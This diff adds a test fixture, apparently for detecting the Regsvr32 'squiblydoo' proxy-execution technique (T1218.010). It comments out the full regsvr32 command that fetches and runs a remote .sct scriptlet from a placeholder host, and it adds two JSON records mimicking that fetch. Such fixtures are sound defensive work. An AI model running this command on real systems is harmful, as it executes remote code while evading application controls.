@@ -1,0 +1,6 @@
+# T1218.010 System Binary Proxy Execution: Regsvr32 — remote COM scriptlet (squiblydoo).
+# regsvr32 /s /n /u /i:http://server/backdoor.sct scrobj.dll fetches a remote .sct scriptlet over HTTP.
+# Marker: GET of a .sct whose RESPONSE is <scriptlet><registration><script> XML (served INERT by nginx).
+# LOLBAS Regsvr32 technique (https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/).
+{"name":"sct-fetch","method":"GET","path":"/backdoor.sct","headers":{"User-Agent":"Microsoft BITS/7.8"}}
+{"name":"sct-fetch-retry","method":"GET","path":"/backdoor.sct","headers":{"User-Agent":"Microsoft BITS/7.8"}}
